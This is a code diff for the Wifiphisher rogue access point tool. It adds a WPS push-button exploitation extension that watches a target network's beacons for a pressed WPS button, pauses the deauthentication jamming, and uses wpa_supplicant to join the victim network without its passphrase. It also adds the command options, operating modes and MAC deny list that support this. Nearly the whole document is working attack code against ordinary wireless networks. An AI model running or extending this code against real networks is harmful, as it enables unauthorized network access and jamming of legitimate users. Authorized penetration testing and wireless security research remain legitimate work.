@@ -1,0 +1,931 @@
+diff --git a/README.md b/README.md
+index bfabb31e..c5401bf4 100644
+--- a/README.md
++++ b/README.md
+@@ -115,6 +115,8 @@ Following are all the options along with their descriptions (also available with
+ ||--logging| Enable logging. Output will be saved to wifiphisher.log file.|
+ |-cM|--channel-monitor|Monitor if the target access point changes the channel.|
+ ||--payload-path| Enable the payload path. Intended for use with scenarios that serve payloads.|
++|-wE|--wpspbc-exploit|Monitor if the button on a WPS-PBC Registrar side is pressed.|
++|-wAI|--wpspbc-assoc-interface|The WLAN interface used for associating to the WPS AccessPoint.|
+ 
+ 
+ ## Screenshots
+diff --git a/tests/test_interfaces.py b/tests/test_interfaces.py
+index c163859b..dd16bd7a 100644
+--- a/tests/test_interfaces.py
++++ b/tests/test_interfaces.py
+@@ -1166,6 +1166,7 @@ def test_is_add_vif_required_one_phy_one_vif_tuple_card_true(self, pyric):
+         """
+         args = mock.Mock()
+         args.internetinterface = None
++        args.wpspbc_assoc_interface = None
+         card = mock.Mock()
+         card.phy = "phy0"
+         pyric.interfaces.return_value = ["wlan0"]
+@@ -1185,6 +1186,7 @@ def test_is_add_vif_required_one_phy_two_vifs_tuple_none_true(self, pyric):
+ 
+         args = mock.Mock()
+         args.internetinterface = None
++        args.wpspbc_assoc_interface = None
+         card = mock.Mock()
+         card.phy = "phy0"
+         pyric.interfaces.return_value = ["wlan0", "wlan1"]
+@@ -1208,6 +1210,8 @@ def test_is_add_vif_required_two_phy_two_vifs_tuple_card_true(self, pyric):
+         card1.phy = "phy1"
+         args = mock.Mock()
+         args.internetinterface = None
++        args.wpspbc_assoc_interface = None
++        card = mock.Mock()
+ 
+         pyric.interfaces.return_value = ["wlan0", "wlan1"]
+         pyric.iswireless.return_value = True
+diff --git a/wifiphisher/common/accesspoint.py b/wifiphisher/common/accesspoint.py
+index 43625419..d8a14d4e 100644
+--- a/wifiphisher/common/accesspoint.py
++++ b/wifiphisher/common/accesspoint.py
+@@ -30,6 +30,7 @@ def __init__(self):
+         self.psk = None
+         # roguehostapd object
+         self.hostapd_object = None
++        self.deny_mac_addrs = []
+ 
+     def set_interface(self, interface):
+         """
+@@ -44,6 +45,35 @@ def set_interface(self, interface):
+ 
+         self.interface = interface
+ 
++    def add_deny_macs(self, deny_mac_addrs):
++        """
++        Add the deny mac addresses
++        :param self: An AccessPoint object
++        :param deny_mac_addrs: list of deny mac addresses
++        :type self: AccessPoint
++        :type deny_mac_addrs: list
++        :return: None
++        :rtype: None
++        """
++
++        self.deny_mac_addrs.extend(deny_mac_addrs)
++
++    def update_black_macs(self):
++        """
++        Update the black mac addresses for hostapd
++
++        :param self: A HostapdConfig object
++        :type self: HostapdConfig
++        :return: None
++        :rtype: None
++        """
++        with open(hostapd_constants.HOSTAPD_CONF_PATH, 'a') as output_fp:
++            output_fp.write('macaddr_acl=0\n')
++            output_fp.write('deny_mac_file='+constants.DENY_MACS_PATH+'\n')
++        with open(constants.DENY_MACS_PATH, 'w') as writer:
++            for mac_addr in self.deny_mac_addrs:
++                writer.write(mac_addr+'\n')
++
+     def set_internet_interface(self, interface):
+         """
+         Set the internet interface
+@@ -184,6 +214,7 @@ def start(self):
+             hostapd_options = {}
+             hostapd_config_obj = hostapd_controller.HostapdConfig()
+             hostapd_config_obj.write_configs(hostapd_config, hostapd_options)
++            self.update_black_macs()
+ 
+             # handle exception if hostapd is not installed in system
+             try:
+@@ -219,6 +250,8 @@ def on_exit(self):
+             subprocess.call('pkill hostapd', shell=True)
+             if os.path.isfile(hostapd_constants.HOSTAPD_CONF_PATH):
+                 os.remove(hostapd_constants.HOSTAPD_CONF_PATH)
++            if os.path.isfile(constants.DENY_MACS_PATH):
++                os.remove(constants.DENY_MACS_PATH)
+ 
+         if os.path.isfile('/var/lib/misc/dnsmasq.leases'):
+             os.remove('/var/lib/misc/dnsmasq.leases')
+diff --git a/wifiphisher/common/constants.py b/wifiphisher/common/constants.py
+index 3af48c7a..059860a1 100644
+--- a/wifiphisher/common/constants.py
++++ b/wifiphisher/common/constants.py
+@@ -12,6 +12,7 @@
+ DEV = 1
+ LURE10_EXTENSION = "lure10"
+ HANDSHAKE_VALIDATE_EXTENSION = "handshakeverify"
++WPSPBC = "wpspbc"
+ DEFAULT_EXTENSIONS = ["deauth"]
+ EXTENSIONS_LOADPATH = "wifiphisher.extensions."
+ PORT = 8080
+@@ -77,6 +78,15 @@
+ # 2 cards, 3 interfaces
+ # i) AP, ii) Extensions, iii) Internet
+ OP_MODE6 = 0x6
++# Advanced and WPS association 0x7
++#  3 cards, 3 interfaces
++#  i) AP, ii) Extensions, iii) Extensions (Managed)
++OP_MODE7 = 0x7
++
++# Advanced and WPS association w/ 1 vif support AP/Monitor 0x8
++# 2 cards, 3 interfaces
++# i) AP, ii) Extensions, iii) Extensions (Managed)
++OP_MODE8 = 0x8
+ 
+ AP_RATES = "\x0c\x12\x18\x24\x30\x48\x60\x6c"
+ 
+@@ -139,3 +149,6 @@
+ 
+ # Fourway handshake extension
+ CONST_A = "Pairwise key expansion"
++
++# RogueAp related
++DENY_MACS_PATH = '/tmp/hostapd.deny'
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index 5cbef582..4635a033 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -11,8 +11,10 @@
+ import scapy.layers.dot11 as dot11
+ import scapy.arch.linux as linux
+ import wifiphisher.common.constants as constants
++import wifiphisher.extensions.deauth as deauth_extension
+ 
+ logger = logging.getLogger(__name__)
++is_deauth_cont = True
+ 
+ 
+ def register_backend_funcs(func):
+@@ -54,6 +56,8 @@ class ExtensionManager(object):
+     * send_output(self): Method that returns in a list
+       of strings the entry logs that we need to output.
+ 
++    * on_exit(self): Method that frees all the used resources
++
+     * each extension can define the backend method as follows:
+       ex:
+ 
+@@ -268,6 +272,9 @@ def on_exit(self):
+             self._socket.close()
+         except AttributeError:
+             pass
++        # Clean resources used by extension modules
++        for extension in self._extensions:
++            extension.on_exit()
+ 
+     def get_channels(self):
+         """
+@@ -378,11 +385,11 @@ def _send(self):
+             for pkt in self._packets_to_send[self._current_channel] + \
+                     self._packets_to_send["*"]:
+                 try:
+-                    logger.debug(
+-                        "Send pkt with addr1:%s addr3:%s subtype:%s in channel:%s",
+-                        pkt.addr1, pkt.addr2, pkt.subtype,
+-                        self._current_channel)
+-                    self._socket.send(pkt)
++                    if is_deauth_cont or not deauth_extension.is_deauth_frame(pkt):
++                        logger.debug("Send pkt with A1:%s A2:%s subtype:%s in channel:%s",
++                                     pkt.addr1, pkt.addr2, pkt.subtype,
++                                     self._current_channel)
++                        self._socket.send(pkt)
+                 except BaseException:
+                     continue
+         time.sleep(1)
+diff --git a/wifiphisher/common/interfaces.py b/wifiphisher/common/interfaces.py
+index 3c8fe450..15324691 100644
+--- a/wifiphisher/common/interfaces.py
++++ b/wifiphisher/common/interfaces.py
+@@ -403,7 +403,7 @@ def is_interface_valid(self, interface_name, mode=None):
+         has been chosen in the set _active
+         :raises InterfaceManagedByNetworkManagerError: If the card is managed and
+                 is being used as deauth/ap mode
+-        .. note: The available modes are monitor, AP and internet
++        .. note: The available modes are monitor, AP, WPS and internet
+             The internet adapter should be put in the _exclude_shutdown set
+             so that it will not be shutdown after the program exits.
+         """
+@@ -418,7 +418,7 @@ def is_interface_valid(self, interface_name, mode=None):
+                 raise InvalidInterfaceError(interface_name)
+ 
+         # add to _exclude_shutdown set if the card is internet adapter
+-        if mode == "internet":
++        if mode == "internet" or mode == "WPS":
+             self._exclude_shutdown.add(interface_name)
+         # raise an error if interface doesn't support the mode
+         if mode != "internet" and interface_adapter.is_managed_by_nm\
+@@ -786,11 +786,15 @@ def get_perfect_card(phy_map_vifs, vif_score_tups):
+     # i.e. phy0 to wlan0
+     phy_to_vifs = defaultdict(list)
+     # store the phy number for the internet access
+-    invalid_phy_number = None
++    invalid_phy_number = list()
+     # record the invalid_phy_number when it is wireless card
+     if args.internetinterface and pyw.iswireless(args.internetinterface):
+         card = pyw.getcard(args.internetinterface)
+-        invalid_phy_number = card.phy
++        invalid_phy_number.append(card.phy)
++
++    if args.wpspbc_assoc_interface:
++        card = pyw.getcard(args.wpspbc_assoc_interface)
++        invalid_phy_number.append(card.phy)
+ 
+     # map the phy# to the virtual interface tuples
+     for vif in [vif for vif in pyw.interfaces() if pyw.iswireless(vif)]:
+@@ -799,7 +803,7 @@ def get_perfect_card(phy_map_vifs, vif_score_tups):
+         score = 0
+         card = pyw.getcard(vif)
+         phy_number = card.phy
+-        if phy_number == invalid_phy_number:
++        if phy_number in invalid_phy_number:
+             continue
+ 
+         supported_modes = pyw.devmodes(card)
+diff --git a/wifiphisher/common/opmode.py b/wifiphisher/common/opmode.py
+index 2e10c590..46e63703 100644
+--- a/wifiphisher/common/opmode.py
++++ b/wifiphisher/common/opmode.py
+@@ -24,8 +24,8 @@ class OpMode(object):
+     def __init__(self):
+         """
+         Construct the class
+-        :param self: An OpModeManager object
+-        :type self: OpModeManager
++        :param self: An OpMode object
++        :type self: OpMode
+         :return: None
+         :rtype: None
+         """
+@@ -39,9 +39,9 @@ def __init__(self):
+     def initialize(self, args):
+         """
+         Initialize the opmode manager
+-        :param self: An OpModeManager object
++        :param self: An OpMode object
+         :param args: An argparse.Namespace object
+-        :type self: OpModeManager
++        :type self: OpMode
+         :type args: argparse.Namespace
+         :return: None
+         :rtype: None
+@@ -54,9 +54,9 @@ def initialize(self, args):
+     def _check_args(self, args):
+         """
+         Checks the given arguments for logic errors.
+-        :param self: An OpModeManager object
++        :param self: An OpMode object
+         :param args: An argparse.Namespace object
+-        :type self: OpModeManager
++        :type self: OpMode
+         :type args: argparse.Namespace
+         :return: None
+         :rtype: None
+@@ -115,14 +115,21 @@ def _check_args(self, args):
+                   '] Only one card was found. Wifiphisher will deauth only '
+                   'on the target AP channel')
+ 
++        # args.wAI should be used with args.wE
++        if args.wpspbc_assoc_interface and not args.wpspbc_exploit:
++            sys.exit(
++                '[' + constants.R + '!' + constants.W +
++                '] --wpspbc-assoc-interface (-wAI) requires --wpspbc-exploit (-wE) option.'
++            )
++
+     def set_opmode(self, args, network_manager):
+         """
+         Sets the operation mode.
+ 
+-        :param self: An OpModeManager object
++        :param self: An OpMode object
+         :param args: An argparse.Namespace object
+         :param network_manager: A NetworkManager object
+-        :type self: OpModeManager
++        :type self: OpMode
+         :type args: argparse.Namespace
+         :type network_manager: NetworkManager
+         :return: None
+@@ -150,17 +157,33 @@ def set_opmode(self, args, network_manager):
+         6) Advanced and Internet w/ 1 vif support AP/Monitor 0x6
+           2 cards, 3 interfaces
+           i) AP, ii) Extensions, iii) Internet
++        7) Advanced and WPS association 0x7
++          3 cards, 3 interfaces
++          i) AP, ii) Extensions (Monitor), iii) Extensions (Managed)
++        8) Advanced and WPS association w/ 1 vif support AP/Monitor 0x8
++          2 cards, 3 interfaces
++          i) AP, ii) Extensions (Monitor), iii) Extensions (Managed)
+         """
+ 
+         if not args.internetinterface and not args.nojamming:
+             if not self._is_one_phy_interface:
+-                self.op_mode = constants.OP_MODE1
+-                logger.info("Starting OP_MODE1 (0x1)")
++                # check if there is WPS association interface
++                if args.wpspbc_assoc_interface:
++                    self.op_mode = constants.OP_MODE7
++                    logger.info("Starting OP_MODE7 (0x7)")
++                else:
++                    self.op_mode = constants.OP_MODE1
++                    logger.info("Starting OP_MODE1 (0x1)")
+             else:
+                 if self._perfect_card is not None:
+                     network_manager.add_virtual_interface(self._perfect_card)
+-                self.op_mode = constants.OP_MODE5
+-                logger.info("Starting OP_MODE5 (0x5)")
++                # check if there is WPS association interface
++                if args.wpspbc_assoc_interface:
++                    self.op_mode = constants.OP_MODE8
++                    logger.info("Starting OP_MODE8 (0x8)")
++                else:
++                    self.op_mode = constants.OP_MODE5
++                    logger.info("Starting OP_MODE5 (0x5)")
+         if args.internetinterface and not args.nojamming:
+             if not self._is_one_phy_interface:
+                 self.op_mode = constants.OP_MODE2
+@@ -180,8 +203,8 @@ def set_opmode(self, args, network_manager):
+ 
+     def internet_sharing_enabled(self):
+         """
+-        :param self: An OpModeManager object
+-        :type self: OpModeManager
++        :param self: An OpMode object
++        :type self: OpMode
+         :return: True if we are operating in a mode that shares Internet
+         access.
+         :rtype: bool
+@@ -191,8 +214,8 @@ def internet_sharing_enabled(self):
+ 
+     def advanced_enabled(self):
+         """
+-        :param self: An OpModeManager object
+-        :type self: OpModeManager
++        :param self: An OpMode object
++        :type self: OpMode
+         :return: True if we are operating in an advanced
+         mode (a mode that leverages two network cards)
+         :rtype: bool
+@@ -200,13 +223,13 @@ def advanced_enabled(self):
+ 
+         return self.op_mode in [
+             constants.OP_MODE1, constants.OP_MODE2, constants.OP_MODE5,
+-            constants.OP_MODE6
++            constants.OP_MODE6, constants.OP_MODE7, constants.OP_MODE8
+         ]
+ 
+     def deauth_enabled(self):
+         """
+-        :param self: An OpModeManager object
+-        :type self: OpModeManager
++        :param self: An OpMode object
++        :type self: OpMode
+         :return: True if we are operating in a mode
+         that deauth is enabled.
+         :rtype: bool
+@@ -214,13 +237,13 @@ def deauth_enabled(self):
+ 
+         return self.op_mode in [
+             constants.OP_MODE1, constants.OP_MODE2, constants.OP_MODE5,
+-            constants.OP_MODE6
++            constants.OP_MODE6, constants.OP_MODE7, constants.OP_MODE8
+         ]
+ 
+     def freq_hopping_enabled(self):
+         """
+-        :param self: An OpModeManager object
+-        :type self: OpModeManager
++        :param self: An OpMode object
++        :type self: OpMode
+         :return: True if we are separating the wireless cards
+         for jamming and lunching AP.
+         :rtype: bool
+@@ -228,7 +251,18 @@ def freq_hopping_enabled(self):
+         lunch ap so it is not allowed to do frequency hopping.
+         """
+ 
+-        return self.op_mode in [constants.OP_MODE1, constants.OP_MODE2]
++        return self.op_mode in [
++            constants.OP_MODE1, constants.OP_MODE2, constants.OP_MODE7
++        ]
++
++    def assoc_enabled(self):
++        """
++        :param self: An OpMode object
++        :type self: OpMode
++        :return: True if we are using managed Extensions(that associate to WLANs)
++        :rtype: bool
++        """
++        return self.op_mode in [constants.OP_MODE7, constants.OP_MODE8]
+ 
+ 
+ def validate_ap_interface(interface):
+@@ -241,7 +275,7 @@ def validate_ap_interface(interface):
+     :rtype: str
+     :raises: argparse.ArgumentTypeError in case of invalid interface
+     """
+-    
++
+     if not(pyric.pyw.iswireless(interface) and \
+         pyric.pyw.isinterface(interface) and \
+         interfaces.does_have_mode(interface, "AP")):
+diff --git a/wifiphisher/extensions/deauth.py b/wifiphisher/extensions/deauth.py
+index f6c89ecc..aa0501b2 100644
+--- a/wifiphisher/extensions/deauth.py
++++ b/wifiphisher/extensions/deauth.py
+@@ -12,6 +12,17 @@
+ 
+ logger = logging.getLogger(__name__)
+ 
++def is_deauth_frame(packet):
++    """
++    Determine if the sending frame is deauth frame
++    :param packet: A scapy.layers.RadioTap object
++    :type packet: scapy.layers.RadioTap
++    :return: True if the frame is belonged to deauth module
++    :rtype: bool
++    """
++    if packet.subtype == 10 or packet.subtype == 12:
++        return True
++    return False
+ 
+ class Deauth(object):
+     """
+@@ -106,8 +117,8 @@ def _is_target(self, packet):
+             try:
+                 essid = packet[dot11.Dot11Elt].info.decode("utf8")
+             except UnicodeDecodeError:
+-                logger.warning("Unable to decode the essid with with bssid {}"
+-                               .format(packet.addr3))
++                logger.warning("Unable to decode the essid with with bssid %s",
++                               packet.addr3)
+                 return False
+ 
+             # only compare essid when -dE is given
+@@ -167,19 +178,19 @@ def get_packet(self, packet):
+                 and self._is_target(packet)):
+             # listen beacon to get the target attacking BSSIDs for the
+             # specified ESSID
+-            packets_to_send += self._craft_packet(
+-                bssid, constants.WIFI_BROADCAST, bssid)
+-            logger.info("Target deauth BSSID found: {0}".format(bssid))
++            packets_to_send += self._craft_packet(bssid,
++                                                  constants.WIFI_BROADCAST,
++                                                  bssid)
++            logger.info("Target deauth BSSID found: %s", bssid)
+             # remember the channel of the given bssid
+             self._deauth_bssids[bssid] = str(channel)
+         elif bssid in self._deauth_bssids:
+             # the bssid is already in the deauth set and we need to check
+             # if the channel of the target AP has been changed
+             if str(channel) != self._deauth_bssids[bssid]:
+-                logger.info("BSSID: {0} changes channel to {1}".format(
+-                    bssid, channel))
+-                self._update_target_ap_frames(
+-                    str(channel), str(self._deauth_bssids[bssid]), bssid)
++                logger.info("BSSID: %s changes channel to %d", bssid, channel)
++                self._update_target_ap_frames(str(channel),
++                                              str(self._deauth_bssids[bssid]), bssid)
+         if bssid not in self._deauth_bssids:
+             return self._packets_to_send
+ 
+@@ -187,9 +198,7 @@ def get_packet(self, packet):
+         if clients:
+             self._observed_clients.add(clients[0])
+             packets_to_send += clients[1]
+-            logger.info(
+-                "Client with BSSID {} is now getting deauthenticated".format(
+-                    clients[0]))
++            logger.info("Client with BSSID %s is now getting deauthenticated", clients[0])
+ 
+         self._packets_to_send[str(channel)] += packets_to_send
+ 
+@@ -203,7 +212,7 @@ def _update_target_ap_frames(self, new_channel, old_channel, bssid):
+         :type self: Deauth
+         :param bssid: Address of the bssid
+         :type new_channel: str
+-        :type old_channel: str 
++        :type old_channel: str
+         :type bssid: str
+         :return: None
+         :rtype: None
+@@ -283,3 +292,13 @@ def send_channels(self):
+                 and not self._data.args.channel_monitor:
+             return [self._data.target_ap_channel]
+         return map(str, constants.ALL_2G_CHANNELS)
++
++    def on_exit(self):
++        """
++        Free all the resources regarding to this module
++        :param self: A Deauth object
++        :type self: Deauth
++        :return: None
++        :rtype: None
++        """
++        pass
+diff --git a/wifiphisher/extensions/handshakeverify.py b/wifiphisher/extensions/handshakeverify.py
+index 4a3a0217..29147c48 100644
+--- a/wifiphisher/extensions/handshakeverify.py
++++ b/wifiphisher/extensions/handshakeverify.py
+@@ -344,3 +344,13 @@ def send_channels(self):
+         """
+ 
+         return []
++
++    def on_exit(self):
++        """
++        Free all the resources regarding to this module
++        :param self: A Handshakeverify object.
++        :type self: Handshakeverify
++        :return: None
++        :rtype: None
++        """
++        pass
+diff --git a/wifiphisher/extensions/lure10.py b/wifiphisher/extensions/lure10.py
+index 87a9139c..e4988c37 100644
+--- a/wifiphisher/extensions/lure10.py
++++ b/wifiphisher/extensions/lure10.py
+@@ -123,3 +123,13 @@ def send_channels(self):
+         """
+ 
+         return [self.data.target_ap_channel]
++
++    def on_exit(self):
++        """
++        :param self: A Lure10 object
++        :type self: Lure10
++        Free all the resources regarding to this module
++        :return: None
++        :rtype: None
++        """
++        pass
+diff --git a/wifiphisher/extensions/wpspbc.py b/wifiphisher/extensions/wpspbc.py
+new file mode 100644
+index 00000000..d50a177c
+--- /dev/null
++++ b/wifiphisher/extensions/wpspbc.py
+@@ -0,0 +1,309 @@
++"""
++Extension that sniffs if there is change for WPS PBC exploitation
++
++Define three WPS states
++
++1) WPS_IDLE: Wait for target AP bringing WPSPBC IE in the beacon
++2) WPS_CONNECTING: If users specify the WPS association interface
++   we can start using wpa_supplicant/wpa_cli to connect to the AP
++3) WPS_CONNECTED: We have connected to the AP
++"""
++
++import logging
++import time
++import os
++import signal
++import subprocess
++from threading import Timer
++from collections import defaultdict
++import scapy.layers.dot11 as dot11
++import wifiphisher.common.extensions as extensions
++
++logger = logging.getLogger(__name__)
++
++WPS_IDLE, WPS_CONNECTING, WPS_CONNECTED = range(3)
++
++# define the enum to string marco
++WPS_2_STR = {
++    WPS_IDLE: "WPS_IDLE",
++    WPS_CONNECTING: "WPS_CONNECTING",
++    WPS_CONNECTED: "WPS_CONNECTED"
++}
++
++
++def kill_wpa_supplicant():
++    """
++    Kill the wpa_supplicant
++    :return: None
++    :rtype: None
++    """
++    proc = subprocess.Popen(['ps', '-A'], stdout=subprocess.PIPE)
++    output = proc.communicate()[0]
++    # total processes in the system
++    sys_procs = output.splitlines()
++    for proc in sys_procs:
++        if 'wpa_supplicant' in proc:
++            pid = int(proc.split(None, 1)[0])
++            os.kill(pid, signal.SIGKILL)
++
++
++class Wpspbc(object):
++    """
++    Handle the wps exploitation process
++    """
++
++    def __init__(self, data):
++        """
++        Setup the class with all the given arguments.
++
++        :param self: A Wpspbc object
++        :param data: Shared data from main engine
++        :type self: Deauth
++        :type data: tuple
++        :return: None
++        :rtype: None
++        """
++        self._data = data
++        self._packets_to_send = defaultdict(list)
++        self._wps_state = WPS_IDLE
++        # to prevent lunch wpa_supplicant multiple times
++        self._is_supplicant_running = False
++        # wps walk time timer
++        self._wps_timer = Timer(120.0, self.wps_timeout_handler)
++
++    def wps_timeout_handler(self):
++        """
++        Handle if state is not in CONNECTED after the 2MIN walk time
++        :param self: A Wpspbc object
++        :type self: Wpspbc
++        :return: None
++        :rtype: None
++        """
++        if self.get_wps_state() != WPS_CONNECTED:
++            self.set_wps_state(WPS_IDLE)
++            extensions.is_deauth_cont = True
++            if self._is_supplicant_running:
++                kill_wpa_supplicant()
++                self._is_supplicant_running = False
++
++    @staticmethod
++    def does_have_wpspbc_ie(packet):
++        """
++        Check if the pbc button is being pressed
++        :param self: A Wpspbc object
++        :param packet: A scapy.layers.RadioTap object
++        :type self: Wpspbc
++        :type packet: scapy.layers.RadioTap
++        :return: None
++        :rtype: None
++        """
++        elt_section = packet[dot11.Dot11Elt]
++        while isinstance(elt_section, dot11.Dot11Elt):
++            # check if WPS IE exists
++            if elt_section.ID == 221 and\
++                    elt_section.info.startswith("\x00P\xf2\x04"):
++                # strip the starting 4 bytes
++                wps_ie_array = [ord(val) for val in elt_section.info[4:]]
++                pos = 0
++                # start looping to find the WPS PBC IE
++                while pos < len(wps_ie_array):
++                    if wps_ie_array[pos] == 0x10 and wps_ie_array[pos
++                                                                  + 1] == 0x12:
++                        return True
++                    else:
++                        data_len = (
++                            wps_ie_array[pos + 2] << 8) + wps_ie_array[pos + 3]
++                        # jump to the next data element by adding
++                        # the len of type/length/data
++                        pos += (2 + 2 + data_len)
++                break
++            elt_section = elt_section.payload
++        return False
++
++    def get_wps_state(self):
++        """
++        Get the current wps state
++
++        :param self: A Wpspbc object
++        :type self: Wpspbc
++        :return: An intger represented the WPS state
++        :rtype: int
++        """
++        return self._wps_state
++
++    def set_wps_state(self, new_state):
++        """
++        Set the wps state
++        :param self: A Wpspbc object
++        :type self: Wpspbc
++        :return: None
++        :rtype: None
++        """
++
++        logger.info("wps state is transiting from {0} to {1}".\
++                    format(WPS_2_STR[self.get_wps_state()],
++                           WPS_2_STR[new_state]))
++        self._wps_state = new_state
++
++    def is_associated(self):
++        """
++        Using wpa_cli to check if the wps interface is getting associated
++        :param self: A Wpspbc object
++        :type self: Wpspbc
++        :return: True if the interface is connected else False
++        :rtype: bool
++        """
++        proc = subprocess.Popen(['wpa_cli', 'status'], stdout=subprocess.PIPE)
++        output = proc.communicate()[0]
++        # not only check the state is in COMPLETED but also needs to check
++        # if we have associated to our own rogueap if the target AP is being
++        # shut down (i.e. supplicant will connect to the OPEN rogue AP if the
++        # target AP is OPEN)
++        if 'COMPLETED' in output and self._data.rogue_ap_mac not in output:
++            return True
++        return False
++
++    def wps_associate(self):
++        """
++        Using wpa_supplicant and wpa_cli to associate to the target
++        WPS Access Point
++        :param self: A Wpspbc object
++        :type self: Wpspbc
++        :return: None
++        :rtype: None
++        """
++        if not self._is_supplicant_running:
++            self._is_supplicant_running = True
++            with open("/tmp/wpa_supplicant.conf", 'w') as conf:
++                conf.write("ctrl_interface=/var/run/wpa_supplicant\n")
++            try:
++                proc = subprocess.Popen(
++                    [
++                        'wpa_supplicant',
++                        '-i' + self._data.args.wpspbc_assoc_interface,
++                        '-Dnl80211', '-c/tmp/wpa_supplicant.conf'
++                    ],
++                    stdout=subprocess.PIPE)
++                time.sleep(2)
++                if proc.poll() is not None:
++                    logger.error("supplicant lunches fail!!")
++                proc = subprocess.Popen(
++                    ['wpa_cli', 'wps_pbc'], stdout=subprocess.PIPE)
++                output = proc.communicate()[0]
++                if 'OK' not in output:
++                    logger.error(
++                        "CONFIG_WPS should be ENABLED when compile wpa_supplicant!!"
++                    )
++                    kill_wpa_supplicant()
++                else:
++                    logger.info(
++                        "Start using wpa_supplicant to connect to WPS AccessPoint"
++                    )
++                    self._wps_timer = Timer(120.0, self.wps_timeout_handler)
++                    self._wps_timer.start()
++            except OSError:
++                logger.error("wpa_supplicant or wpa_cli are not installed!")
++
++    def wps_state_handler(self, packet):
++        """
++        Handler for wps state transition
++        :param self: A Wpspbc object
++        :param packet: A scapy.layers.RadioTap object
++        :type self: Wpspbc
++        :type packet: scapy.layers.RadioTap
++        :return: None
++        :rtype: None
++        """
++        # check if the frame has wps pbc IE
++        if packet.haslayer(dot11.Dot11Beacon) and\
++                packet.addr3 == self._data.target_ap_bssid:
++            has_pbc = self.does_have_wpspbc_ie(packet)
++            if self.get_wps_state() == WPS_IDLE:
++                if has_pbc:
++                    extensions.is_deauth_cont = False
++                    self.set_wps_state(WPS_CONNECTING)
++            elif self.get_wps_state() == WPS_CONNECTING:
++                # if we didn't connect to the WPS in the 2MIN walk time
++                if not has_pbc and not self._wps_timer.is_alive():
++                    self.set_wps_state(WPS_IDLE)
++                    # start deauthing again
++                    extensions.is_deauth_cont = True
++                # if users specify the wps association interface we start
++                # the automatic association here
++                else:
++                    if self._data.args.wpspbc_assoc_interface:
++                        self.wps_associate()
++        if self._is_supplicant_running:
++            is_assoc = self.is_associated()
++            # if state is not CONNECTED and timer is not running
++            if not is_assoc and not self._wps_timer.is_alive():
++                self.set_wps_state(WPS_IDLE)
++                extensions.is_deauth_cont = True
++                self._is_supplicant_running = False
++                kill_wpa_supplicant()
++            elif self.get_wps_state() == WPS_CONNECTING:
++                if is_assoc:
++                    self.set_wps_state(WPS_CONNECTED)
++                    # stop the walk time timer
++                    if self._wps_timer.is_alive():
++                        self._wps_timer.cancel()
++
++    def get_packet(self, packet):
++        """
++        Process the Dot11 packets
++
++        :param self: A Wpspbc object
++        :param packet: A scapy.layers.RadioTap object
++        :type self: Deauth
++        :type packet: scapy.layers.RadioTap
++        :return: A tuple with channel list followed by packets list
++        :rtype: tuple
++        """
++        try:
++            bssid = packet.addr3
++        except AttributeError:
++            logger.debug("Malformed frame doesn't contain address fields")
++            return self._packets_to_send
++        self.wps_state_handler(packet)
++
++        return self._packets_to_send
++
++    def send_output(self):
++        """
++        Get any relevant output message
++
++        :param self: A Wpspbc object
++        :type self: Wpspbc
++        :return: A list with all the message entries
++        :rtype: list
++        """
++        if self.get_wps_state() == WPS_CONNECTED:
++            return ["WPS PBC CONNECTED!"]
++        elif self.get_wps_state() == WPS_CONNECTING:
++            return ["WPS PBC button is being pressed for the target AP!"]
++        return [""]
++
++    def send_channels(self):
++        """
++        Send channes to subscribe
++
++        :param self: A Wpspbc object
++        :type self: Wpspbc
++        :return: A list with all interested channels
++        :rtype: list
++        """
++        return [self._data.target_ap_channel]
++
++    def on_exit(self):
++        """
++        Free all the resources regarding to this module
++        :param self: A Wpspbc object
++        :type self: Wpspbc
++        :return: None
++        :rtype: None
++        """
++        self.set_wps_state(WPS_IDLE)
++        if os.path.isfile('/tmp/wpa_supplicant.conf'):
++            os.remove('/tmp/wpa_supplicant.conf')
++        if self._is_supplicant_running:
++            kill_wpa_supplicant()
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 151d7a63..aae63ef0 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -125,11 +125,15 @@ def parse_args():
+     parser.add_argument(
+         "--payload-path",
+         help=("Payload path for scenarios serving a payload"))
+-    parser.add_argument(
+-        "-cM",
+-        "--channel-monitor",
+-        help="Monitor if target access point changes the channel.",
+-        action='store_true')
++    parser.add_argument("-cM", "--channel-monitor",
++                        help="Monitor if target access point changes the channel.",
++                        action="store_true")
++    parser.add_argument("-wE", "--wpspbc-exploit",
++                        help="Monitor if the button on a WPS-PBC Registrar is pressed.",
++                        action="store_true")
++    parser.add_argument("-wAI", "--wpspbc-assoc-interface",
++                        help="The WLAN interface used for associating to the WPS AccessPoint.",
++                        )
+ 
+     return parser.parse_args()
+ 
+@@ -288,6 +292,12 @@ def start(self):
+                             internet_interface)
+                 logger.info("Selecting %s interface for accessing internet",
+                             args.internetinterface)
++            # check if the interface for WPS is valid
++            if self.opmode.assoc_enabled():
++                if self.network_manager.is_interface_valid(
++                        args.wpspbc_assoc_interface, "WPS"):
++                    logger.info("Selecting %s interface for WPS association",
++                                args.wpspbc_assoc_interface)
+             if self.opmode.advanced_enabled():
+                 if args.jamminginterface and args.apinterface:
+                     if self.network_manager.is_interface_valid(
+@@ -488,6 +498,10 @@ def start(self):
+         self.access_point.set_interface(ap_iface)
+         self.access_point.set_channel(channel)
+         self.access_point.set_essid(essid)
++        if args.wpspbc_assoc_interface:
++            wps_mac = self.network_manager.get_interface_mac(
++                args.wpspbc_assoc_interface)
++            self.access_point.add_deny_macs([wps_mac])
+         if args.presharedkey:
+             self.access_point.set_psk(args.presharedkey)
+         if self.opmode.internet_sharing_enabled():
+@@ -520,6 +534,8 @@ def start(self):
+                 extensions.append(LURE10_EXTENSION)
+             if args.handshake_capture:
+                 extensions.append(HANDSHAKE_VALIDATE_EXTENSION)
++            if args.wpspbc_exploit:
++                extensions.append(WPSPBC)
+             self.em.set_extensions(extensions)
+             self.em.init_extensions(shared_data)
+             self.em.start_extensions()
